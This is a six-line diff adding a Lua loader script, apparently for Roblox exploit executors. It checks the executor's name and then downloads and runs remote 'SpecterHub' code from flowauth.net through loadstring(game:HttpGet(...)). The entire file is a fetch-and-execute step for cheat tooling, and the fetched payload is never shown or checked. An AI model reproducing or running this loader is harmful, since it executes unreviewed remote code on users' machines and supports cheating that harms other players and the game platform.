@@ -1,0 +1,6 @@
+local executorName = (identifyexecutor and identifyexecutor()) or "Unknown"
+if string.lower(executorName) == "sirhurt" then
+    loadstring(game:HttpGet("https://flowauth.net/v1/loaders/SpecterHubc.lua"))()
+else
+    loadstring(game:HttpGet("https://flowauth.net/v1/loaders/SpecterHub.lua"))()
+end
